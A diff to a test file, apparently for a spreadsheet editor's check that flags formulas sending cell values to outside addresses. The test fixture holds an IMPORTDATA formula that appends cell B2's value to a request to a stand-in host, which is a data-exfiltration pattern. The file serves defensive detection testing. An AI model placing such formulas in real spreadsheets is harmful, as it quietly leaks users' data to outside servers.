@@ -315,13 +315,16 @@ test('online.card: many long addresses push the formulas that hand values on out
   const far = `=IMPORTDATA("https://a.example.com/${'q'.repeat(300)}?q="&B2)`;
   const rows = Array.from({ length: 20 }, (_, i): Typed[] => [`A-${i}`, 'none']);
   const x = await lab(t, { rows: [['Order', 'Page'], ...rows, [], [far]] });
-  const cells = rows.map((_, i): [string, string] => [
-    `B${i + 2}`,
-    `https://site-${i}.example.org/${'p'.repeat(1_500)}`,
-  ]);
+  // A card shows three hundred letters of each address; in this writing they are three bytes each.
+  const cells = ['A', 'B'].flatMap((column) =>
+    rows.map((_, i): [string, string] => [
+      `${column}${i + 2}`,
+      `https://${column}-${i}.example.org/${'頁'.repeat(1_500)}`,
+    ]),
+  );
   const card = asked(x, await x.edit(x.w, x.source, set(...cells)));
   assert.match(card, /hand values to the outside.*A23 \(IMPORTDATA\)/);
-  assert.match(card, /site-0\.example\.org/);
+  assert.match(card, /Addresses in it:.*A-0\.example\.org/s);
 });
 
 test('online.arrange: rows among which the formula of another cell fills cells are not sorted', async (t) => {
